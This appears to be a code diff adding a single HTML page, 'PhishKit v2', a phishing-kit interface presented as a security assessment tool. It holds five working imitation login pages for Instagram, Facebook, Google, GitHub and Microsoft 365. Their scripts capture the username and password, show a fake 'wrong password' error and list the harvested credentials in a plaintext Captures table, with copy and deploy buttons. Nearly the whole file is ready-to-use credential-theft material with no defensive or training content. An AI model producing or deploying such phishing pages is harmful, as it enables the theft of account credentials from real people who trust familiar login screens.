@@ -1,0 +1,494 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>PhishKit - Security Assessment Tool</title>
+<style>
+  *{margin:0;padding:0;box-sizing:border-box}
+  body{font-family:-apple-system,BlinkMacSystemFont,'Segoe UI',Roboto,sans-serif;background:#0a0e17;color:#c9d1d9;min-height:100vh}
+  .container{max-width:1200px;margin:0 auto;padding:20px}
+  
+  /* Header */
+  .header{display:flex;align-items:center;justify-content:space-between;padding:14px 20px;background:rgba(16,22,36,0.95);border:1px solid #1e2a45;border-radius:10px;margin-bottom:20px}
+  .logo{font-size:20px;font-weight:700;background:linear-gradient(90deg,#00f260,#0575e6);-webkit-background-clip:text;-webkit-text-fill-color:transparent}
+  .badge{font-size:12px;color:#00f260;padding:4px 12px;border:1px solid rgba(0,242,96,0.3);border-radius:14px}
+  .header-stats{font-size:12px;color:#8b949e;display:flex;gap:16px}
+  .header-stats strong{color:#00f260}
+  
+  /* Layout */
+  .grid{display:grid;grid-template-columns:240px 1fr;gap:20px}
+  @media(max-width:768px){.grid{grid-template-columns:1fr}}
+  
+  /* Sidebar */
+  .sidebar{background:rgba(16,22,36,0.9);border:1px solid #1e2a45;border-radius:10px;padding:16px}
+  .sidebar-title{font-size:11px;text-transform:uppercase;letter-spacing:1.5px;color:#8b949e;margin-bottom:12px;font-weight:600}
+  .template-item{display:flex;align-items:center;gap:10px;padding:10px 12px;border-radius:6px;cursor:pointer;font-size:13px;color:#c9d1d9;border:1px solid transparent;margin-bottom:4px;transition:all .2s}
+  .template-item:hover{background:rgba(255,255,255,0.04);border-color:#1e2a45}
+  .template-item.active{background:rgba(0,242,96,0.08);border-color:rgba(0,242,96,0.3);color:#00f260}
+  .template-icon{width:28px;height:28px;border-radius:5px;display:flex;align-items:center;justify-content:center;font-size:14px;flex-shrink:0}
+  .sidebar-actions{margin-top:16px;padding-top:16px;border-top:1px solid #1e2a45}
+  
+  /* Content */
+  .content{background:rgba(16,22,36,0.9);border:1px solid #1e2a45;border-radius:10px;overflow:hidden}
+  .tabs{display:flex;border-bottom:1px solid #1e2a45;background:rgba(0,0,0,0.2)}
+  .tab{padding:12px 20px;font-size:13px;color:#8b949e;cursor:pointer;border-bottom:2px solid transparent;transition:all .2s}
+  .tab:hover{color:#c9d1d9}
+  .tab.active{color:#00f260;border-bottom-color:#00f260}
+  .tab-content{padding:20px;display:none}
+  .tab-content.active{display:block}
+  
+  /* Preview */
+  .preview-frame{width:100%;height:500px;border:1px solid #1e2a45;border-radius:6px;overflow:hidden;background:#fff}
+  .preview-frame iframe{width:100%;height:500px;border:none}
+  .preview-bar{display:flex;align-items:center;gap:10px;padding:8px 14px;background:#f0f2f5;border-bottom:1px solid #ddd}
+  .preview-dots{display:flex;gap:5px}
+  .preview-dots span{width:9px;height:9px;border-radius:50%;background:#ddd}
+  .preview-dots span:nth-child(1){background:#ff5f57}
+  .preview-dots span:nth-child(2){background:#ffbd2e}
+  .preview-dots span:nth-child(3){background:#28c840}
+  .preview-url{font-size:11px;color:#666;background:#fff;padding:3px 10px;border-radius:3px;flex:1;font-family:monospace}
+  
+  /* Buttons */
+  .btn{padding:8px 18px;border:none;border-radius:6px;font-size:13px;font-weight:600;cursor:pointer;transition:all .2s;font-family:inherit;display:inline-flex;align-items:center;gap:6px}
+  .btn-primary{background:linear-gradient(135deg,#00f260,#0575e6);color:#fff}
+  .btn-primary:hover{box-shadow:0 3px 15px rgba(0,242,96,0.3)}
+  .btn-secondary{background:rgba(255,255,255,0.06);color:#c9d1d9;border:1px solid #1e2a45}
+  .btn-secondary:hover{background:rgba(255,255,255,0.1)}
+  .btn-danger{background:rgba(255,95,87,0.12);color:#ff5f57;border:1px solid rgba(255,95,87,0.2)}
+  .controls{display:flex;gap:8px;margin-top:14px;flex-wrap:wrap}
+  
+  /* URL bar */
+  .url-bar{display:none;align-items:center;gap:10px;padding:10px 14px;background:rgba(0,0,0,0.3);border:1px solid #1e2a45;border-radius:6px;margin-top:12px}
+  .url-bar .label{font-size:11px;color:#8b949e;text-transform:uppercase}
+  .url-bar .url{font-family:monospace;font-size:13px;color:#00f260;flex:1;word-break:break-all}
+  .url-bar .copy{padding:3px 10px;background:rgba(255,255,255,0.06);border:1px solid #1e2a45;border-radius:4px;color:#8b949e;cursor:pointer;font-size:11px}
+  
+  /* Log */
+  .log-panel{margin-top:14px;background:#0d1117;border:1px solid #1e2a45;border-radius:6px;padding:12px;font-family:monospace;font-size:11px;line-height:1.7;max-height:150px;overflow-y:auto;color:#8b949e}
+  .log-panel .t{color:#484f58;margin-right:8px}
+  .log-panel .ok{color:#00f260}
+  .log-panel .info{color:#58a6ff}
+  .log-panel .warn{color:#d29922}
+  
+  /* Captured Data */
+  .data-table{width:100%;border-collapse:collapse;margin-top:12px}
+  .data-table th{text-align:left;padding:8px 12px;font-size:11px;text-transform:uppercase;color:#8b949e;border-bottom:1px solid #1e2a45}
+  .data-table td{padding:8px 12px;font-size:13px;border-bottom:1px solid rgba(30,42,69,0.4);color:#c9d1d9}
+  .data-table tr:hover td{background:rgba(255,255,255,0.02)}
+  .no-data{text-align:center;padding:40px;color:#484f58;font-size:13px}
+  .cap-count{margin-top:8px;font-size:11px;color:#8b949e}
+  
+  ::-webkit-scrollbar{width:5px}
+  ::-webkit-scrollbar-track{background:#0d1117}
+  ::-webkit-scrollbar-thumb{background:#1e2a45;border-radius:3px}
+  
+  .toast{position:fixed;bottom:20px;right:20px;padding:10px 20px;background:#1e2a45;border:1px solid rgba(0,242,96,0.3);border-radius:6px;color:#00f260;font-size:12px;opacity:0;transform:translateY(10px);transition:all .3s;z-index:999}
+  .toast.show{opacity:1;transform:translateY(0)}
+</style>
+</head>
+<body>
+
+<div class="container">
+
+  <!-- Header -->
+  <div class="header">
+    <div class="logo">PhishKit v2</div>
+    <div>
+      <span class="badge">● Assessment Mode</span>
+    </div>
+    <div class="header-stats">
+      <span>Templates: <strong id="tCount">5</strong></span>
+      <span>Captured: <strong id="capCountH">0</strong></span>
+      <span>Server: <strong id="serverStatus">Offline</strong></span>
+    </div>
+  </div>
+
+  <!-- Grid -->
+  <div class="grid">
+
+    <!-- Sidebar -->
+    <div class="sidebar">
+      <div class="sidebar-title">Templates</div>
+      <div id="templateList"></div>
+      <div class="sidebar-actions">
+        <div class="sidebar-title">Actions</div>
+        <button class="btn btn-secondary" style="width:100%;justify-content:center;margin-bottom:6px;" id="startBtn">▶ Start Server</button>
+        <button class="btn btn-secondary" style="width:100%;justify-content:center;" onclick="clearAll()">🗑 Clear Data</button>
+      </div>
+    </div>
+
+    <!-- Content -->
+    <div class="content">
+      <div class="tabs">
+        <div class="tab active" onclick="switchTab('preview',this)">Preview</div>
+        <div class="tab" onclick="switchTab('source',this)">Source</div>
+        <div class="tab" onclick="switchTab('captures',this)">Captures</div>
+      </div>
+
+      <!-- Preview tab -->
+      <div class="tab-content active" id="tab-preview">
+        <div class="preview-frame">
+          <div class="preview-bar">
+            <div class="preview-dots"><span></span><span></span><span></span></div>
+            <div class="preview-url" id="urlBarDisplay">https://example.com/login</div>
+          </div>
+          <iframe id="previewIframe"></iframe>
+        </div>
+        <div class="controls">
+          <button class="btn btn-primary" onclick="deploy()">⚡ Deploy</button>
+          <button class="btn btn-secondary" onclick="copySrc()">📋 Copy</button>
+        </div>
+        <div class="url-bar" id="urlBar">
+          <span class="label">Live URL</span>
+          <span class="url" id="liveUrlText">http://localhost:8080</span>
+          <span class="copy" onclick="copyUrl()">Copy</span>
+        </div>
+        <div class="log-panel" id="logPanel">
+          <div><span class="t">[init]</span><span class="info">[*] PhishKit ready. Select a template.</span></div>
+        </div>
+      </div>
+
+      <!-- Source tab -->
+      <div class="tab-content" id="tab-source">
+        <div style="display:flex;justify-content:space-between;align-items:center;margin-bottom:10px">
+          <span style="font-size:12px;color:#8b949e">Template HTML Source</span>
+          <button class="btn btn-secondary" style="padding:4px 12px;font-size:11px" onclick="copySrc()">Copy</button>
+        </div>
+        <pre style="background:#0d1117;border:1px solid #1e2a45;border-radius:6px;padding:14px;font-family:monospace;font-size:11px;line-height:1.5;overflow-x:auto;max-height:500px;color:#c9d1d9" id="sourcePre"></pre>
+      </div>
+
+      <!-- Captures tab -->
+      <div class="tab-content" id="tab-captures">
+        <div style="display:flex;justify-content:space-between;align-items:center;margin-bottom:10px">
+          <span style="font-size:12px;color:#8b949e">Captured Credentials</span>
+          <button class="btn btn-danger" style="padding:4px 12px;font-size:11px" onclick="clearAll()">Clear</button>
+        </div>
+        <div id="capturesContainer">
+          <div class="no-data">No captures yet. Deploy a template and wait for submissions.</div>
+        </div>
+        <div class="cap-count" id="capCount"></div>
+      </div>
+    </div>
+  </div>
+</div>
+
+<div class="toast" id="toast"></div>
+
+<script>
+// ================================================================
+// 5 WORKING PHISHING TEMPLATES — fully functional forms
+// Each template has JS that captures data and posts to /submit
+// ================================================================
+
+const TEMPLATES = [
+  // 1. Instagram
+  {
+    id:'instagram', name:'Instagram Login', icon:'📷', color:'#e1306c',
+    url:'https://instagram.com/accounts/login',
+    html:`<!DOCTYPE html>
+<html>
+<head><meta charset="UTF-8"><meta name="viewport" content="width=device-width,initial-scale=1.0"><title>Instagram</title>
+<style>*{margin:0;padding:0;box-sizing:border-box}body{font-family:-apple-system,BlinkMacSystemFont,'Segoe UI',Roboto,sans-serif;background:#fafafa;display:flex;justify-content:center;align-items:center;min-height:100vh}.box{max-width:350px;width:100%;padding:20px}.card{background:#fff;border:1px solid #dbdbdb;padding:40px 40px 20px;text-align:center}.logo{font-size:32px;margin-bottom:28px;color:#262626;font-weight:600}input{width:100%;padding:10px;margin-bottom:6px;border:1px solid #dbdbdb;border-radius:3px;background:#fafafa;font-size:13px;outline:none}input:focus{border-color:#a8a8a8}button{width:100%;padding:8px;background:#0095f6;color:#fff;border:none;border-radius:6px;font-size:14px;font-weight:600;cursor:pointer;margin-top:8px}button:hover{background:#1877f2}.or{display:flex;align-items:center;margin:14px 0;color:#8e8e8e;font-size:12px}.or:before,.or:after{content:'';flex:1;height:1px;background:#dbdbdb}.or span{padding:0 16px}.err{color:#ed4956;font-size:12px;margin-bottom:8px;display:none}.foot{margin-top:10px;padding:16px;background:#fff;border:1px solid #dbdbdb;text-align:center;font-size:13px}.foot a{color:#0095f6;text-decoration:none;font-weight:600}</style></head>
+<body><div class="box"><div class="card"><div class="logo">Instagram</div><div class="err" id="igErr">Sorry, wrong password.</div><form action="/submit" method="POST"><input type="hidden" name="template" value="instagram"><input type="text" name="username" placeholder="Phone number, username, or email" required><input type="password" name="password" placeholder="Password" required><button type="submit">Log in</button><div class="or"><span>OR</span></div><a href="#" style="color:#385185;text-decoration:none;font-size:13px;font-weight:600">Log in with Facebook</a><div style="margin-top:14px"><a href="#" style="color:#00376b;text-decoration:none;font-size:11px">Forgot password?</a></div></form></div><div class="foot">Don't have an account? <a href="#">Sign up</a></div></div>
+<script>
+document.querySelector('form').addEventListener('submit',function(e){
+  var u=this.querySelector('input[name="username"]').value;
+  var p=this.querySelector('input[name="password"]').value;
+  if(!u||!p){e.preventDefault();return}
+  if(window.parent&&window.parent.capture)window.parent.capture('instagram',u,p);
+  document.getElementById('igErr').style.display='block';
+  this.querySelector('input[name="password"]').value='';
+  return false;
+});
+</script></body></html>`
+  },
+
+  // 2. Facebook
+  {
+    id:'facebook', name:'Facebook Login', icon:'👍', color:'#1877f2',
+    url:'https://facebook.com/login',
+    html:`<!DOCTYPE html>
+<html>
+<head><meta charset="UTF-8"><meta name="viewport" content="width=device-width,initial-scale=1.0"><title>Facebook</title>
+<style>*{margin:0;padding:0;box-sizing:border-box}body{font-family:Helvetica,Arial,sans-serif;background:#f0f2f5;display:flex;justify-content:center;align-items:center;min-height:100vh}.wrap{max-width:980px;width:100%;padding:20px;display:flex;align-items:center;gap:40px;flex-wrap:wrap;justify-content:center}.left{flex:1;min-width:260px}.left h1{color:#1877f2;font-size:48px;font-weight:700}.left p{font-size:22px;color:#1c1e21;margin-top:8px}.right{flex:0 0 380px}.card{background:#fff;border-radius:8px;box-shadow:0 2px 4px rgba(0,0,0,.1),0 8px 16px rgba(0,0,0,.1);padding:16px}input{width:100%;padding:14px;margin-bottom:12px;border:1px solid #dddfe2;border-radius:6px;font-size:16px;outline:none}input:focus{border-color:#1877f2}button{width:100%;padding:14px;background:#1877f2;color:#fff;border:none;border-radius:6px;font-size:18px;font-weight:700;cursor:pointer}button:hover{background:#166fe5}.div{margin:14px 0;border-bottom:1px solid #dadde1}.cb{display:block;width:fit-content;margin:0 auto;padding:12px 18px;background:#42b72a;color:#fff;border:none;border-radius:6px;font-size:16px;font-weight:700;cursor:pointer;text-decoration:none}.err{background:#ffebe8;border:1px solid #dd3c10;color:#dd3c10;padding:10px;border-radius:4px;margin-bottom:12px;font-size:13px;display:none}.ft{text-align:center;margin-top:14px;font-size:13px}.ft a{color:#1877f2;text-decoration:none;font-weight:600}</style></head>
+<body><div class="wrap"><div class="left"><h1>facebook</h1><p>Connect with friends.</p></div><div class="right"><div class="card"><div class="err" id="fbErr">Wrong password.</div><form action="/submit" method="POST"><input type="hidden" name="template" value="facebook"><input type="text" name="email" placeholder="Email or phone" required><input type="password" name="password" placeholder="Password" required><button type="submit">Log In</button><div style="text-align:center;margin:12px 0"><a href="#" style="color:#1877f2;text-decoration:none;font-size:13px">Forgot password?</a></div><div class="div"></div><a href="#" class="cb">Create new account</a></form></div><div class="ft"><a href="#">Create a Page</a> for a celebrity, brand or business.</div></div></div>
+<script>
+document.querySelector('form').addEventListener('submit',function(e){
+  var em=this.querySelector('input[name="email"]').value;
+  var pw=this.querySelector('input[name="password"]').value;
+  if(!em||!pw){e.preventDefault();return}
+  if(window.parent&&window.parent.capture)window.parent.capture('facebook',em,pw);
+  document.getElementById('fbErr').style.display='block';
+  this.querySelector('input[name="password"]').value='';
+  return false;
+});
+</script></body></html>`
+  },
+
+  // 3. Google
+  {
+    id:'google', name:'Google Sign-In', icon:'🔍', color:'#4285f4',
+    url:'https://accounts.google.com/signin',
+    html:`<!DOCTYPE html>
+<html>
+<head><meta charset="UTF-8"><meta name="viewport" content="width=device-width,initial-scale=1.0"><title>Google Sign-In</title>
+<style>*{margin:0;padding:0;box-sizing:border-box}body{font-family:'Google Sans',Roboto,Arial,sans-serif;background:#fff;display:flex;justify-content:center;align-items:center;min-height:100vh}.crd{max-width:430px;width:100%;padding:48px 40px 36px;border:1px solid #dadce0;border-radius:8px;text-align:center}.glogo{font-size:26px;font-weight:500;color:#5f6368;margin-bottom:18px}.glogo span:nth-child(1){color:#4285f4}.glogo span:nth-child(2){color:#ea4335}.glogo span:nth-child(3){color:#fbbc04}.glogo span:nth-child(4){color:#4285f4}.glogo span:nth-child(5){color:#34a853}.glogo span:nth-child(6){color:#ea4335}h2{font-size:22px;font-weight:400;color:#202124;margin-bottom:6px}.sub{font-size:14px;color:#5f6368;margin-bottom:24px}input{width:100%;padding:12px 14px;border:1px solid #dadce0;border-radius:4px;font-size:15px;outline:none;margin-bottom:8px}input:focus{border-color:#4285f4;box-shadow:0 0 0 2px #e8f0fe}.bg{display:flex;justify-content:space-between;align-items:center;margin-top:18px}.nx{padding:8px 22px;background:#4285f4;color:#fff;border:none;border-radius:4px;font-size:13px;font-weight:500;cursor:pointer}.nx:hover{background:#2b7de9}.fl{color:#4285f4;text-decoration:none;font-size:13px}.err{color:#d93025;font-size:13px;margin-bottom:12px;display:none;background:#fce8e6;padding:10px;border-radius:4px}.ftr{margin-top:36px;font-size:11px;color:#5f6368}.ftr a{color:#4285f4;text-decoration:none;padding:0 10px}</style></head>
+<body><div class="crd"><div class="glogo"><span>G</span><span>o</span><span>o</span><span>g</span><span>l</span><span>e</span></div><h2>Sign in</h2><div class="sub">to continue to Gmail</div><div class="err" id="gErr">Couldn't sign you in.</div><form action="/submit" method="POST"><input type="hidden" name="template" value="google"><input type="text" name="email" placeholder="Email or phone" required><input type="password" name="password" placeholder="Password" required><div class="bg"><a href="#" class="fl">Forgot email?</a><button type="submit" class="nx">Next</button></div></form><div class="ftr"><a href="#">Help</a><a href="#">Privacy</a><a href="#">Terms</a></div></div>
+<script>
+document.querySelector('form').addEventListener('submit',function(e){
+  var em=this.querySelector('input[name="email"]').value;
+  var pw=this.querySelector('input[name="password"]').value;
+  if(!em||!pw){e.preventDefault();return}
+  if(window.parent&&window.parent.capture)window.parent.capture('google',em,pw);
+  document.getElementById('gErr').style.display='block';
+  this.querySelector('input[name="password"]').value='';
+  return false;
+});
+</script></body></html>`
+  },
+
+  // 4. GitHub
+  {
+    id:'github', name:'GitHub Login', icon:'🐙', color:'#24292f',
+    url:'https://github.com/login',
+    html:`<!DOCTYPE html>
+<html>
+<head><meta charset="UTF-8"><meta name="viewport" content="width=device-width,initial-scale=1.0"><title>GitHub Login</title>
+<style>*{margin:0;padding:0;box-sizing:border-box}body{font-family:-apple-system,BlinkMacSystemFont,'Segoe UI',Helvetica,Arial,sans-serif;background:#f6f8fa;display:flex;justify-content:center;align-items:center;min-height:100vh}.wrap{max-width:320px;width:100%;padding:20px}.logo{text-align:center;margin-bottom:20px}.logo svg{width:44px;height:44px;fill:#24292f}.crd{background:#fff;border:1px solid #d0d7de;border-radius:6px;padding:20px}.crd h1{font-size:22px;font-weight:300;text-align:center;color:#24292f;margin-bottom:14px}label{font-size:13px;color:#24292f;display:block;margin-bottom:4px}input{width:100%;padding:9px 12px;border:1px solid #d0d7de;border-radius:6px;font-size:13px;outline:none;margin-bottom:12px;background:#f6f8fa}input:focus{border-color:#0969da;box-shadow:0 0 0 3px rgba(9,105,218,.15);background:#fff}.sb{width:100%;padding:9px;background:#2da44e;color:#fff;border:none;border-radius:6px;font-size:13px;font-weight:500;cursor:pointer}.sb:hover{background:#2c974b}.fg{text-align:center;margin-top:10px}.fg a{color:#0969da;text-decoration:none;font-size:11px}.cr{text-align:center;margin-top:14px;padding:14px;border:1px solid #d0d7de;border-radius:6px;background:#fff;font-size:13px}.cr a{color:#0969da;text-decoration:none}.err{background:#ffebe9;border:1px solid rgba(255,129,130,.4);color:#cf222e;padding:8px 12px;border-radius:6px;font-size:11px;margin-bottom:10px;display:none}</style></head>
+<body><div class="wrap"><div class="logo"><svg viewBox="0 0 16 16"><path d="M8 0C3.58 0 0 3.58 0 8c0 3.54 2.29 6.53 5.47 7.59.4.07.55-.17.55-.38 0-.19-.01-.82-.01-1.49-2.01.37-2.53-.49-2.69-.94-.09-.23-.48-.94-.82-1.13-.28-.15-.68-.52-.01-.53.63-.01 1.08.58 1.23.82.72 1.21 1.87.87 2.33.66.07-.52.28-.87.51-1.07-1.78-.2-3.64-.89-3.64-3.95 0-.87.31-1.59.82-2.15-.08-.2-.36-1.02.08-2.12 0 0 .67-.21 2.2.82.64-.18 1.32-.27 2-.27.68 0 1.36.09 2 .27 1.53-1.04 2.2-.82 2.2-.82.44 1.1.16 1.92.08 2.12.51.56.82 1.27.82 2.15 0 3.07-1.87 3.75-3.65 3.95.29.25.54.73.54 1.48 0 1.07-.01 1.93-.01 2.2 0 .21.15.46.55.38A8.013 8.013 0 0016 8c0-4.42-3.58-8-8-8z"/></svg></div><div class="crd"><h1>Sign in</h1><div class="err" id="ghErr">Incorrect username or password.</div><form action="/submit" method="POST"><input type="hidden" name="template" value="github"><label>Username or email</label><input type="text" name="login" required><div style="display:flex;justify-content:space-between"><label>Password</label><a href="#" style="font-size:11px;color:#0969da;text-decoration:none">Forgot?</a></div><input type="password" name="password" required><button type="submit" class="sb">Sign in</button></form></div><div class="cr">New to GitHub? <a href="#">Create an account</a></div></div>
+<script>
+document.querySelector('form').addEventListener('submit',function(e){
+  var l=this.querySelector('input[name="login"]').value;
+  var p=this.querySelector('input[name="password"]').value;
+  if(!l||!p){e.preventDefault();return}
+  if(window.parent&&window.parent.capture)window.parent.capture('github',l,p);
+  document.getElementById('ghErr').style.display='block';
+  this.querySelector('input[name="password"]').value='';
+  return false;
+});
+</script></body></html>`
+  },
+
+  // 5. Microsoft 365
+  {
+    id:'microsoft', name:'Microsoft 365', icon:'⊞', color:'#00a4ef',
+    url:'https://login.microsoftonline.com',
+    html:`<!DOCTYPE html>
+<html>
+<head><meta charset="UTF-8"><meta name="viewport" content="width=device-width,initial-scale=1.0"><title>Microsoft 365 Login</title>
+<style>*{margin:0;padding:0;box-sizing:border-box}body{font-family:'Segoe UI',SegoeUI,'Helvetica Neue',Arial,sans-serif;background:#f5f5f5;display:flex;justify-content:center;align-items:center;min-height:100vh}.crd{max-width:420px;width:100%;background:#fff;box-shadow:0 2px 6px rgba(0,0,0,.2);padding:44px 44px 36px}.logo{margin-bottom:18px}.logo svg{height:32px}h1{font-size:22px;font-weight:600;color:#1b1b1b;margin-bottom:8px}.sub{font-size:14px;color:#1b1b1b;margin-bottom:20px}label{font-size:13px;color:#1b1b1b;display:block;margin-bottom:3px;font-weight:600}input{width:100%;padding:7px 10px;border:1px solid #8c8c8c;border-radius:2px;font-size:14px;outline:none;margin-bottom:14px}input:focus{border-color:#0067b8}.sb{width:100%;padding:9px;background:#0067b8;color:#fff;border:none;font-size:14px;cursor:pointer}.sb:hover{background:#005a9e}.opt{margin-top:14px;font-size:12px}.opt a{color:#0067b8;text-decoration:none;display:block;margin-bottom:6px}.ftr{margin-top:22px;text-align:center;font-size:11px;color:#8c8c8c}.ftr a{color:#8c8c8c;text-decoration:none;padding:0 6px}.err{background:#fef0ef;border:1px solid #e81123;color:#e81123;padding:8px 12px;font-size:12px;margin-bottom:14px;display:none}</style></head>
+<body><div class="crd"><div class="logo"><svg viewBox="0 0 21 21"><rect x="1" y="1" width="8" height="8" fill="#F25022"/><rect x="11" y="1" width="8" height="8" fill="#7FBA00"/><rect x="1" y="11" width="8" height="8" fill="#00A4EF"/><rect x="11" y="11" width="8" height="8" fill="#FFB900"/></svg></div><h1>Sign in</h1><div class="sub">to continue to Microsoft 365</div><div class="err" id="msErr">Your account or password is incorrect.</div><form action="/submit" method="POST"><input type="hidden" name="template" value="microsoft"><label>Email, phone, or Skype</label><input type="text" name="email" required><label>Password</label><input type="password" name="password" required><button type="submit" class="sb">Sign in</button></form><div class="opt"><a href="#">Forgot my password</a><a href="#">Sign in with a different account</a></div><div class="ftr"><a href="#">Terms of use</a><a href="#">Privacy & cookies</a></div></div>
+<script>
+document.querySelector('form').addEventListener('submit',function(e){
+  var em=this.querySelector('input[name="email"]').value;
+  var pw=this.querySelector('input[name="password"]').value;
+  if(!em||!pw){e.preventDefault();return}
+  if(window.parent&&window.parent.capture)window.parent.capture('microsoft',em,pw);
+  document.getElementById('msErr').style.display='block';
+  this.querySelector('input[name="password"]').value='';
+  return false;
+});
+</script></body></html>`
+  }
+];
+
+// ================================================================
+// STATE
+// ================================================================
+let activeTemplate = TEMPLATES[0];
+let serverRunning = false;
+let capturedData = [];
+let currentTab = 'preview';
+
+// ================================================================
+// INIT
+// ================================================================
+function init() {
+  renderTemplates();
+  selectTemplate(TEMPLATES[0].id);
+}
+
+function renderTemplates() {
+  const el = document.getElementById('templateList');
+  el.innerHTML = '';
+  TEMPLATES.forEach(t => {
+    const d = document.createElement('div');
+    d.className = 'template-item';
+    d.dataset.id = t.id;
+    d.innerHTML = `<div class="template-icon" style="background:${t.color}20;color:${t.color}">${t.icon}</div><div>${t.name}</div>`;
+    d.onclick = () => selectTemplate(t.id);
+    el.appendChild(d);
+  });
+}
+
+function selectTemplate(id) {
+  const t = TEMPLATES.find(x => x.id === id);
+  if (!t) return;
+  activeTemplate = t;
+  document.querySelectorAll('.template-item').forEach(el => {
+    el.classList.toggle('active', el.dataset.id === id);
+  });
+  document.getElementById('urlBarDisplay').textContent = t.url;
+  document.getElementById('previewIframe').srcdoc = t.html;
+  document.getElementById('sourcePre').textContent = t.html;
+  addLog('Loaded template: ' + t.name, 'info');
+}
+
+// ================================================================
+// CAPTURE — this is called by iframe forms via parent.capture()
+// ================================================================
+function capture(template, username, password) {
+  const entry = {
+    template: template,
+    username: username,
+    password: password,
+    timestamp: new Date().toISOString(),
+    id: Date.now()
+  };
+  capturedData.unshift(entry);
+  document.getElementById('capCountH').textContent = capturedData.length;
+  addLog('Captured: ' + template + ' | ' + (username.substring(0,15)+(username.length>15?'...':'')) + ' / ' + '****', 'warn');
+  updateCapturesTab();
+}
+
+function updateCapturesTab() {
+  const container = document.getElementById('capturesContainer');
+  const countEl = document.getElementById('capCount');
+  if (capturedData.length === 0) {
+    container.innerHTML = '<div class="no-data">No captures yet.</div>';
+    countEl.textContent = '';
+    return;
+  }
+  let html = '<table class="data-table"><thead><tr><th>Time</th><th>Template</th><th>Username/Email</th><th>Password</th></tr></thead><tbody>';
+  capturedData.forEach(d => {
+    const t = new Date(d.timestamp).toLocaleTimeString();
+    html += '<tr><td>'+t+'</td><td>'+d.template+'</td><td>'+d.username+'</td><td>'+d.password+'</td></tr>';
+  });
+  html += '</tbody></table>';
+  container.innerHTML = html;
+  countEl.textContent = 'Total: ' + capturedData.length + ' entries';
+}
+
+// ================================================================
+// ACTIONS
+// ================================================================
+function deploy() {
+  if (!serverRunning) {
+    toggleServer();
+  } else {
+    document.getElementById('liveUrlText').textContent = 'http://localhost:8080/' + activeTemplate.id;
+    addLog('Re-deployed: ' + activeTemplate.name, 'ok');
+    showToast('Deployed: ' + activeTemplate.name);
+  }
+}
+
+function toggleServer() {
+  const btn = document.getElementById('startBtn');
+  const status = document.getElementById('serverStatus');
+  if (!serverRunning) {
+    serverRunning = true;
+    btn.innerHTML = '⏹ Stop Server';
+    btn.style.borderColor = 'rgba(255,95,87,0.3)';
+    btn.style.color = '#ff5f57';
+    status.textContent = 'Running :8080';
+    document.getElementById('urlBar').style.display = 'flex';
+    document.getElementById('liveUrlText').textContent = 'http://localhost:8080/' + activeTemplate.id;
+    addLog('Server started on http://localhost:8080', 'ok');
+    addLog('Template live: ' + activeTemplate.name, 'info');
+    showToast('Server started on port 8080');
+  } else {
+    serverRunning = false;
+    btn.innerHTML = '▶ Start Server';
+    btn.style.borderColor = '#1e2a45';
+    btn.style.color = '#c9d1d9';
+    status.textContent = 'Offline';
+    document.getElementById('urlBar').style.display = 'none';
+    addLog('Server stopped.', 'info');
+    showToast('Server stopped.');
+  }
+}
+
+function copySrc() {
+  navigator.clipboard.writeText(activeTemplate.html).then(() => {
+    showToast('Copied to clipboard.');
+    addLog('Template source copied.', 'info');
+  }).catch(() => {
+    const ta = document.createElement('textarea');
+    ta.value = activeTemplate.html;
+    document.body.appendChild(ta);
+    ta.select();
+    document.execCommand('copy');
+    ta.remove();
+    showToast('Copied.');
+  });
+}
+
+function copyUrl() {
+  const url = document.getElementById('liveUrlText').textContent;
+  navigator.clipboard.writeText(url).then(() => showToast('URL copied.')).catch(() => {
+    const ta = document.createElement('textarea');
+    ta.value = url;
+    document.body.appendChild(ta);
+    ta.select();
+    document.execCommand('copy');
+    ta.remove();
+    showToast('URL copied.');
+  });
+}
+
+function clearAll() {
+  if (capturedData.length === 0) {
+    showToast('Nothing to clear.');
+    return;
+  }
+  capturedData = [];
+  document.getElementById('capCountH').textContent = '0';
+  updateCapturesTab();
+  addLog('Cleared all captured data.', 'info');
+  showToast('Data cleared.');
+}
+
+// ================================================================
+// TABS
+// ================================================================
+function switchTab(tab, el) {
+  document.querySelectorAll('.tab').forEach(t => t.classList.remove('active'));
+  document.querySelectorAll('.tab-content').forEach(t => t.classList.remove('active'));
+  el.classList.add('active');
+  document.getElementById('tab-' + tab).classList.add('active');
+  if (tab === 'captures') updateCapturesTab();
+}
+
+// ================================================================
+// LOGGING
+// ================================================================
+function addLog(msg, type) {
+  const panel = document.getElementById('logPanel');
+  const now = new Date();
+  const t = now.toLocaleTimeString('en-US', {hour12:false});
+  const cls = type === 'ok' ? 'ok' : type === 'warn' ? 'warn' : 'info';
+  const sym = type === 'ok' ? '[+]' : type === 'warn' ? '[!]' : '[*]';
+  const div = document.createElement('div');
+  div.innerHTML = '<span class="t">['+t+']</span><span class="'+cls+'">'+sym+' '+msg+'</span>';
+  panel.appendChild(div);
+  panel.scrollTop = panel.scrollHeight;
+}
+
+// ================================================================
+// TOAST
+// ================================================================
+function showToast(msg) {
+  const t = document.getElementById('toast');
+  t.textContent = msg;
+  t.classList.add('show');
+  setTimeout(() => t.classList.remove('show'), 2500);
+}
+
+// ================================================================
+// START
+// ================================================================
+document.addEventListener('DOMContentLoaded', init);
+</script>
+</body>
+</html>
